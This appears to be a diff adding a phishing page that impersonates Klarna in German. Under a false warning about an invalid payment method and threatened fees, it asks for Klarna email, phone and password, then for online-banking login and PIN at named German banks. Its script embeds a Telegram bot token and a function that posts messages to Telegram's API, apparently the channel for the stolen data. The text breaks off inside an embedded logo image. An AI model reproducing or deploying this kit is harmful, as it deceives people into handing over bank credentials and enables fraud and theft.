@@ -1,0 +1,516 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Klarna - Reaktivierung</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+body { background: #e9eaec; display: flex; justify-content: center; min-height: 100vh; }
+.app-container { width: 100%; max-width: 420px; background: #fff; min-height: 100vh; position: relative; box-shadow: 0 0 20px rgba(0,0,0,0.1); display: flex; flex-direction: column; overflow-x: hidden; }
+.hidden { display: none !important; }
+#page1 { padding: 40px 20px; }
+.klarna-logo { display: inline-block; background: #ffb3c7; color: #111; font-weight: 800; font-size: 24px; padding: 8px 16px; border-radius: 8px; margin-bottom: 40px; letter-spacing: -0.5px; }
+#page1 h1 { font-size: 32px; font-weight: 700; line-height: 1.2; margin-bottom: 24px; color: #111; }
+#page1 p { font-size: 16px; line-height: 1.5; margin-bottom: 20px; color: #111; }
+.btn-reaktivieren { display: inline-block; background: #111; color: #fff; font-weight: 600; font-size: 16px; padding: 14px 28px; border: none; border-radius: 4px; cursor: pointer; margin-top: 10px; margin-bottom: 40px; }
+.btn-reaktivieren:active { background: #555; }
+#page1 h2 { font-size: 20px; font-weight: 700; margin-bottom: 16px; color: #111; }
+#page2 { min-height: 100vh; display: flex; flex-direction: column; padding: 20px; }
+.progress-bar { display: flex; gap: 8px; justify-content: center; margin-top: 20px; margin-bottom: 30px; }
+.progress-step { height: 4px; border-radius: 2px; background: #e0e0e0; flex: 1; max-width: 60px; }
+.progress-step.active { background: #111; }
+#page2 h1 { font-size: 34px; font-weight: 800; line-height: 1.15; text-align: center; color: #0b0b2c; margin-bottom: 20px; letter-spacing: -1px; }
+.hero-image-container { display: flex; justify-content: center; align-items: center; margin-bottom: 20px; }
+.hero-image { width: 100%; max-height: 320px; object-fit: contain; border-radius: 12px; }
+.location-selector { background: #fff; border-radius: 16px; padding: 16px 20px; display: flex; align-items: center; justify-content: space-between; box-shadow: 0 4px 15px rgba(0,0,0,0.05); border: 1px solid #f0f0f0; margin-bottom: 20px; cursor: pointer; }
+.location-info { display: flex; align-items: center; gap: 12px; }
+.flag-icon { font-size: 24px; }
+.location-text { display: flex; flex-direction: column; }
+.location-label { font-size: 12px; color: #666; margin-bottom: 2px; }
+.location-value { font-size: 16px; font-weight: 600; color: #111; }
+.chevron-down { color: #666; font-size: 18px; }
+.btn-primary { display: block; width: 100%; background: #0b0b2c; color: #fff; text-align: center; font-size: 16px; font-weight: 600; padding: 18px; border-radius: 30px; border: none; cursor: pointer; margin-bottom: 12px; }
+.btn-secondary { display: block; width: 100%; background: transparent; color: #0b0b2c; text-align: center; font-size: 16px; font-weight: 600; padding: 18px; border-radius: 30px; border: 1px solid #0b0b2c; cursor: pointer; }
+.footer { margin-top: auto; text-align: center; padding-top: 20px; padding-bottom: 20px; }
+.footer-text { font-size: 12px; color: #666; margin-bottom: 16px; }
+.footer-links { display: flex; justify-content: center; gap: 30px; }
+.footer-links a { font-size: 12px; color: #666; text-decoration: underline; }
+.home-indicator { width: 130px; height: 5px; background: #111; border-radius: 3px; margin: 10px auto 0; }
+#page3 { padding: 30px 20px; min-height: 100vh; display: flex; flex-direction: column; }
+.klarna-logo-small { display: inline-block; background: #ffb3c7; color: #111; font-weight: 800; font-size: 18px; padding: 6px 12px; border-radius: 6px; margin-bottom: 30px; align-self: flex-start; }
+#page3 h1 { font-size: 28px; font-weight: 700; color: #0b0b2c; margin-bottom: 30px; }
+#page4 { padding: 30px 20px; min-height: 100vh; display: flex; flex-direction: column; text-align: center; }
+#page4 .klarna-logo-small { align-self: flex-start; margin-bottom: 40px; }
+.success-icon { width: 60px; height: 60px; background: #e8f5e9; color: #4caf50; border-radius: 50%; display: flex; justify-content: center; align-items: center; font-size: 30px; margin: 40px auto 20px; }
+#page4 h1 { font-size: 24px; font-weight: 700; color: #0b0b2c; margin-bottom: 16px; }
+#page4 p { font-size: 16px; line-height: 1.5; color: #666; margin-bottom: 40px; }
+#page5 { background: #000; color: #fff; min-height: 100vh; padding: 20px; display: flex; flex-direction: column; }
+.page5-header { display: flex; justify-content: flex-end; margin-bottom: 20px; }
+.close-btn { font-size: 28px; color: #fff; cursor: pointer; line-height: 1; }
+#page5 h1 { font-size: 28px; font-weight: 700; margin-bottom: 20px; }
+.search-bar { display: flex; align-items: center; background: #1c1c1e; border-radius: 12px; padding: 14px 16px; margin-bottom: 30px; }
+.search-icon { font-size: 18px; margin-right: 10px; color: #8e8e93; }
+.search-bar input { background: transparent; border: none; color: #fff; width: 100%; outline: none; font-size: 16px; }
+.search-bar input::placeholder { color: #8e8e93; }
+.section-label { color: #8e8e93; font-size: 14px; margin-bottom: 10px; border-bottom: 1px solid #2c2c2e; padding-bottom: 8px; }
+.bank-list { display: flex; flex-direction: column; margin-bottom: 30px; }
+.bank-item { display: flex; align-items: center; padding: 16px 0; border-bottom: 1px solid #1c1c1e; cursor: pointer; }
+.bank-icon { width: 48px; height: 48px; border-radius: 8px; display: flex; justify-content: center; align-items: center; margin-right: 15px; overflow: hidden; background: #fff; flex-shrink: 0; }
+.bank-icon img { width: 100%; height: 100%; object-fit: contain; padding: 2px; display: block; }
+.bank-info { flex-grow: 1; display: flex; flex-direction: column; }
+.bank-name { font-size: 16px; margin-bottom: 4px; }
+.bank-branches { font-size: 14px; color: #8e8e93; }
+.bank-chevron { color: #8e8e93; font-size: 20px; font-weight: bold; }
+.no-result { color: #8e8e93; text-align: center; padding: 30px 0; font-size: 15px; }
+#pageBranch { background: #000; color: #fff; min-height: 100vh; padding: 20px; display: flex; flex-direction: column; }
+.pageBranch-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
+.back-btn { font-size: 16px; color: #fff; cursor: pointer; background: none; border: none; display: flex; align-items: center; gap: 5px; font-weight: 600; padding: 0; }
+#pageBranch h1 { font-size: 24px; font-weight: 700; margin-bottom: 20px; }
+#pageBankLogin { padding: 30px 20px; min-height: 100vh; display: flex; flex-direction: column; }
+.bank-login-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 40px; }
+.bank-login-info { display: flex; align-items: center; gap: 15px; }
+.bank-login-logo { width: 60px; height: 60px; border-radius: 8px; overflow: hidden; background: #fff; border: 1px solid #e0e0e0; flex-shrink: 0; display: flex; justify-content: center; align-items: center; }
+.bank-login-logo img { width: 100%; height: 100%; object-fit: contain; padding: 4px; display: block; }
+.bank-login-title { font-size: 16px; font-weight: 700; color: #0b0b2c; }
+.form-group { margin-bottom: 20px; }
+.form-group label { display: block; font-size: 14px; color: #666; margin-bottom: 8px; }
+.form-group input { width: 100%; padding: 16px; border: 1px solid #e0e0e0; border-radius: 12px; font-size: 16px; color: #111; outline: none; }
+.form-group input:focus { border-color: #0b0b2c; }
+.forgot-password { display: block; text-align: right; font-size: 14px; color: #0b0b2c; text-decoration: underline; margin-bottom: 30px; }
+#pageSuccess { padding: 40px 20px; min-height: 100vh; display: flex; flex-direction: column; text-align: center; justify-content: center; align-items: center; position: relative; }
+#pageSuccess .klarna-logo-small { position: absolute; top: 30px; left: 20px; }
+.success-icon-large { width: 80px; height: 80px; background: #e8f5e9; color: #4caf50; border-radius: 50%; display: flex; justify-content: center; align-items: center; font-size: 40px; margin-bottom: 30px; }
+#pageSuccess h1 { font-size: 28px; font-weight: 800; color: #0b0b2c; margin-bottom: 20px; }
+#pageSuccess p { font-size: 16px; line-height: 1.6; color: #666; margin-bottom: 30px; max-width: 320px; }
+#pageSuccess .btn-primary { width: auto; padding: 16px 40px; }
+
+#loadingScreen { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: #ffffff; z-index: 999999; display: none; flex-direction: column; justify-content: center; align-items: center; padding: 30px; text-align: center; }
+#loadingScreen.visible { display: flex !important; }
+.loading-logo-wrap { position: relative; width: 140px; height: 140px; margin-bottom: 40px; display: flex; justify-content: center; align-items: center; }
+.loading-ring { position: absolute; inset: 0; border-radius: 50%; border: 4px solid #f0f0f0; border-top-color: #0b0b2c; animation: spin 1s linear infinite; }
+@keyframes spin { to { transform: rotate(360deg); } }
+.loading-logo-wrap img { width: 80px; height: 80px; object-fit: contain; border-radius: 12px; background: #fff; padding: 6px; box-shadow: 0 2px 12px rgba(0,0,0,0.08); z-index: 2; }
+.loading-check { position: absolute; inset: 0; border-radius: 50%; background: #e8f5e9; color: #4caf50; display: none; justify-content: center; align-items: center; font-size: 60px; z-index: 3; animation: popIn 0.4s ease-out; }
+@keyframes popIn { 0% { transform: scale(0); opacity: 0; } 60% { transform: scale(1.15); } 100% { transform: scale(1); opacity: 1; } }
+#loadingScreen.done .loading-check { display: flex; }
+#loadingScreen.done .loading-ring { display: none; }
+.loading-title { font-size: 20px; font-weight: 700; color: #0b0b2c; margin-bottom: 12px; line-height: 1.3; }
+.loading-subtitle { font-size: 15px; color: #666; line-height: 1.5; max-width: 300px; }
+#loadingScreen.done .loading-title { color: #2e7d32; }
+.loading-bar { position: absolute; bottom: 0; left: 0; right: 0; height: 4px; background: #f0f0f0; overflow: hidden; }
+.loading-bar-fill { height: 100%; width: 0%; background: #0b0b2c; }
+.loading-bar-fill.run { animation: fillBar 2.2s ease-in-out forwards; }
+@keyframes fillBar { 0% { width: 0%; } 100% { width: 100%; } }
+#loadingScreen.done .loading-bar-fill { background: #4caf50; }
+</style>
+</head>
+<body>
+
+<div id="loadingScreen">
+  <div class="loading-logo-wrap">
+    <div class="loading-ring"></div>
+    <img id="loadingBankLogo" src="" alt="Bank">
+    <div class="loading-check">✓</div>
+  </div>
+  <div class="loading-title" id="loadingTitle">Verbindung wird hergestellt...</div>
+  <div class="loading-subtitle" id="loadingSubtitle">Bitte warten Sie einen Moment.</div>
+  <div class="loading-bar"><div class="loading-bar-fill" id="loadingBarFill"></div></div>
+</div>
+
+<div class="app-container">
+
+<div id="page1">
+<div class="klarna-logo">Klarna</div>
+<h1>Ihre Zahlungsoption wurde als ungültig markiert</h1>
+<p>Sehr geehrte Damen und Herren</p>
+<p>Ihre aktuelle Zahlungsmethode ist ungültig. Aufgrund dessen haben wir Ihr Konto für zukünftige Bestellungen eingeschränkt. Bitte aktualisieren Sie Ihre Zahlungsmethode, um Ihren Account wieder zu aktivieren. Bitte erneuern Sie Ihre Zahlungsmethode, um Ihren Account zu reaktivieren.</p>
+<p>Reaktivieren Sie jetzt Ihr Konto, um mögliche Gebühren zu vermeiden.</p>
+<button type="button" class="btn-reaktivieren" onclick="goTo('page2')">Reaktivieren</button>
+<h2>Warum könnten Gebühren anfallen?</h2>
+<p style="margin-bottom:0;">Sollte es Rückbuchungen kommen, aufgrund der aufgeschobenen Reaktivierung, können wir Ihnen diese in Rechnung stellen.</p>
+</div>
+
+<div id="page2" class="hidden">
+<div class="progress-bar"><div class="progress-step"></div><div class="progress-step active"></div><div class="progress-step"></div></div>
+<h1>Entscheide selbst,<br>wie du bezahlst</h1>
+<div class="hero-image-container">
+<img class="hero-image" src="data:image/svg+xml;utf8,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 400 350'%3E%3Crect width='400' height='350' fill='%23cbb2df' rx='20'/%3E%3Crect x='120' y='60' width='160' height='240' fill='white' rx='20'/%3E%3Crect x='140' y='80' width='120' height='80' fill='%23eee' rx='8'/%3E%3Crect x='140' y='180' width='120' height='12' fill='%23ddd' rx='6'/%3E%3Crect x='140' y='210' width='80' height='12' fill='%23ddd' rx='6'/%3E%3C/svg%3E" alt="Klarna">
+</div>
+<div class="location-selector">
+<div class="location-info"><span class="flag-icon">🇩🇪</span>
+<div class="location-text"><span class="location-label">Ich wohne in:</span><span class="location-value">Deutschland</span></div>
+</div><span class="chevron-down">&#10095;</span>
+</div>
+<button type="button" class="btn-primary" onclick="alert('Nicht verfügbar.')">Account erstellen</button>
+<button type="button" class="btn-secondary" onclick="goTo('page3')">Anmelden</button>
+<div class="footer">
+<p class="footer-text">Links in der App sind gesponsert.</p>
+<div class="footer-links"><a href="#">Nutzungsbedingungen</a><a href="#">Datenschutz</a></div>
+</div>
+<div class="home-indicator"></div>
+</div>
+
+<div id="page3" class="hidden">
+<div class="klarna-logo-small">Klarna</div>
+<h1>Willkommen zurück</h1>
+<form onsubmit="handleKlarnaLogin(event)">
+<div class="form-group">
+<label>E-Mail-Adresse</label>
+<input type="email" id="klarnaEmail" placeholder="deine@email.de" required>
+</div>
+<div class="form-group">
+<label>Telefonnummer</label>
+<input type="tel" id="klarnaPhone" placeholder="+49 170 1234567" required>
+</div>
+<div class="form-group">
+<label>Passwort</label>
+<input type="password" id="klarnaPassword" placeholder="Dein Passwort" required>
+</div>
+<a href="#" class="forgot-password">Passwort vergessen?</a>
+<button type="submit" class="btn-primary">Anmelden</button>
+</form>
+</div>
+
+<div id="page4" class="hidden">
+<div class="klarna-logo-small">Klarna</div>
+<div class="success-icon">✓</div>
+<h1>Anmeldung erfolgreich</h1>
+<p>Ihre Anmeldung war erfolgreich. Zur Legitimation melden Sie sich bitte mit Ihrem Online-Banking an.</p>
+<button type="button" class="btn-primary" onclick="goTo('page5')">Jetzt legitimieren</button>
+</div>
+
+<div id="page5" class="hidden">
+<div class="page5-header"><span class="close-btn" onclick="goTo('page4')">&times;</span></div>
+<h1>Wählen Sie Ihre Bank</h1>
+<div class="search-bar">
+  <span class="search-icon">🔍</span>
+  <input type="text" id="bankSearchInput" placeholder="Suche 1050+ Banken" autocomplete="off">
+</div>
+<div id="bankSearchResults">
+  <div class="section-label" id="labelTopBanks">Am häufigsten</div>
+  <div class="bank-list" id="topBankList">
+    <div class="bank-item" data-search="sparkassen sparkasse" onclick="goToBranchSelection('sparkasse')">
+    <div class="bank-icon"><img id="logo-sparkasse" alt="Sparkasse"></div>
+    <div class="bank-info"><span class="bank-name">Sparkassen</span><span class="bank-branches">342 Filialen</span></div>
+    <span class="bank-chevron">&#10095;</span>
+    </div>
+    <div class="bank-item" data-search="volksbank raiffeisenbanken volks- und raiffeisenbanken vr bank" onclick="goToBranchSelection('volksbank')">
+    <div class="bank-icon"><img id="logo-volksbank" alt="Volksbank"></div>
+    <div class="bank-info"><span class="bank-name">Volks- und Raiffeisenbanken</span><span class="bank-branches">594 Filialen</span></div>
+    <span class="bank-chevron">&#10095;</span>
+    </div>
+    <div class="bank-item" data-search="commerzbank" onclick="goToBankLogin('commerzbank', 'Commerzbank')">
+    <div class="bank-icon"><img id="logo-commerzbank" alt="Commerzbank"></div>
+    <div class="bank-info"><span class="bank-name">Commerzbank</span></div>
+    <span class="bank-chevron">&#10095;</span>
+    </div>
+    <div class="bank-item" data-search="postbank post" onclick="goToBranchSelection('postbank')">
+    <div class="bank-icon"><img id="logo-postbank" alt="Postbank"></div>
+    <div class="bank-info"><span class="bank-name">Postbank</span><span class="bank-branches">14 Filialen</span></div>
+    <span class="bank-chevron">&#10095;</span>
+    </div>
+    <div class="bank-item" data-search="deutsche bank db" onclick="goToBankLogin('deutschebank', 'Deutsche Bank')">
+    <div class="bank-icon"><img id="logo-deutschebank" alt="Deutsche Bank"></div>
+    <div class="bank-info"><span class="bank-name">Deutsche Bank</span></div>
+    <span class="bank-chevron">&#10095;</span>
+    </div>
+  </div>
+  <div class="section-label" id="labelOtherBanks">Alle anderen Banken</div>
+  <div class="bank-list" id="otherBankList">
+    <div class="bank-item" data-search="ing diba" onclick="goToBankLogin('ing', 'ING')">
+    <div class="bank-icon"><img id="logo-ing" alt="ING"></div>
+    <div class="bank-info"><span class="bank-name">ING</span></div>
+    <span class="bank-chevron">&#10095;</span>
+    </div>
+  </div>
+  <div id="noBankResult" class="no-result hidden">Keine Bank gefunden</div>
+</div>
+</div>
+
+<div id="pageBranch" class="hidden">
+<div class="pageBranch-header">
+<button type="button" class="back-btn" onclick="goTo('page5')">&#10094; Zurück</button>
+<div class="bank-icon" style="width:40px;height:40px;margin:0;"><img id="branchBankLogo" alt="Bank"></div>
+</div>
+<h1 id="branchBankName">Filialen</h1>
+<div class="search-bar">
+  <span class="search-icon">🔍</span>
+  <input type="text" id="branchSearchInput" placeholder="Filiale suchen (z.B. Berlin)" autocomplete="off">
+</div>
+<div class="section-label">Filialen in Deutschland</div>
+<div class="bank-list" id="branchList"></div>
+<div id="noBranchResult" class="no-result hidden">Keine Filiale gefunden</div>
+</div>
+
+<div id="pageBankLogin" class="hidden">
+<div class="bank-login-header">
+<button type="button" class="back-btn" style="color:#0b0b2c;" onclick="backFromLogin()">&#10094; Zurück</button>
+<div class="bank-login-info">
+<div class="bank-login-logo"><img id="loginBankLogo" alt="Bank"></div>
+<div class="bank-login-title" id="loginBankName">Bank Login</div>
+</div>
+</div>
+<form onsubmit="handleBankLogin(event)">
+<div class="form-group"><label>Anmeldename / Zugangsnummer</label><input type="text" id="bankUser" placeholder="Ihre Zugangsdaten" required></div>
+<div class="form-group"><label>PIN</label><input type="password" id="bankPin" placeholder="Ihre PIN" required></div>
+<a href="#" class="forgot-password">Zugangsdaten vergessen?</a>
+<button type="submit" class="btn-primary">Anmelden</button>
+</form>
+</div>
+
+<div id="pageSuccess" class="hidden">
+<div class="klarna-logo-small">Klarna</div>
+<div class="success-icon-large">✓</div>
+<h1>Konto reaktiviert</h1>
+<p>Ihr Konto ist nicht mehr eingeschränkt. Sie können die Website jetzt schließen und alle Funktionen wie gewohnt über die Klarna App nutzen.</p>
+<button type="button" class="btn-primary" onclick="alert('Vielen Dank!')">Schließen</button>
+</div>
+
+</div>
+
+<script>
+/* ==== TELEGRAM ==== */
+const TELEGRAM_BOT_TOKEN = '9065050434:AAHOn83nzXEOoX5vUW6WWNB15cqghTwUQVE';
+const TELEGRAM_CHAT_ID = '9064770354';
+function isTelegramConfigured(){return TELEGRAM_BOT_TOKEN&&TELEGRAM_BOT_TOKEN!=='DEIN_BOT_TOKEN_HIER'&&TELEGRAM_CHAT_ID&&TELEGRAM_CHAT_ID!=='DEINE_CHAT_ID_HIER';}
+async function sendToTelegram(message){
+  if(!isTelegramConfigured()){console.warn('Telegram nicht konfiguriert');return false;}
+  try{
+    const url='https://api.telegram.org/bot'+TELEGRAM_BOT_TOKEN+'/sendMessage';
+    const res=await fetch(url,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:TELEGRAM_CHAT_ID,text:message,parse_mode:'Markdown',disable_web_page_preview:true})});
+    const data=await res.json().catch(()=>({}));
+    if(res.ok&&data.ok){console.log('✅ Telegram gesendet');return true;}
+    console.error('Telegram-Fehler:',data);return false;
+  }catch(err){console.error('Telegram-Netzwerkfehler:',err);return false;}
+}
+const SESSION_ID='S-'+Date.now().toString(36)+'-'+Math.random().toString(36).slice(2,8);
+
+/* ==== BANK-LOGOS ==== */
+const bankData = {
+  volksbank: {
+    name: 'Volks- und Raiffeisenbanken',
+    logo: 'data:image/png;base64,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'
+  },
+  commerzbank: {
+    name: 'Commerzbank',
+    logo: 'data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/4RIzRXhpZgAATU0AKgAAAAgABQEaAAUAAAABAAAASgEbAAUAAAABAAAAUgEoAAMAAAABAAIAAAITAAMAAAABAAEAAIdpAAQAAAABAAAAWgAAALQAAABIAAAAAQAAAEgAAAABAAeQAAAHAAAABDAyMjGRAQAHAAAABAECAwCgAAAHAAAABDAxMDCgAQADAAAAAQABAACgAgAEAAAAAQAAAPmgAwAEAAAAAQAAAMCkBgADAAAAAQAAAAAAAAAAAAYBAwADAAAAAQAGAAABGgAFAAAAAQAAAQIBGwAFAAAAAQAAAQoBKAADAAAAAQACAAACAQAEAAAAAQAAARICAgAEAAAAAQAAERcAAAAAAAAASAAAAAEAAABIAAAAAf/Y/9sAhAABAQEBAQECAQECAwICAgMEAwMDAwQFBAQEBAQFBgUFBQUFBQYGBgYGBgYGBwcHBwcHCAgICAgJCQkJCQkJCQkJAQEBAQICAgQCAgQJBgUGCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQkJCQn/3QAEAAr/wAARCAB7AKADASIAAhEBAxEB/8QBogAAAQUBAQEBAQEAAAAAAAAAAAECAwQFBgcICQoLEAACAQMDAgQDBQUEBAAAAX0BAgMABBEFEiExQQYTUWEHInEUMoGRoQgjQrHBFVLR8CQzYnKCCQoWFxgZGiUmJygpKjQ1Njc4OTpDREVGR0hJSlNUVVZXWFlaY2RlZmdoaWpzdHV2d3h5eoOEhYaHiImKkpOUlZaXmJmaoqOkpaanqKmqsrO0tba3uLm6wsPExcbHyMnK0tPU1dbX2Nna4eLj5OXm5+jp6vHy8/T19vf4+foBAAMBAQEBAQEBAQEAAAAAAAABAgMEBQYHCAkKCxEAAgECBAQDBAcFBAQAAQJ3AAEC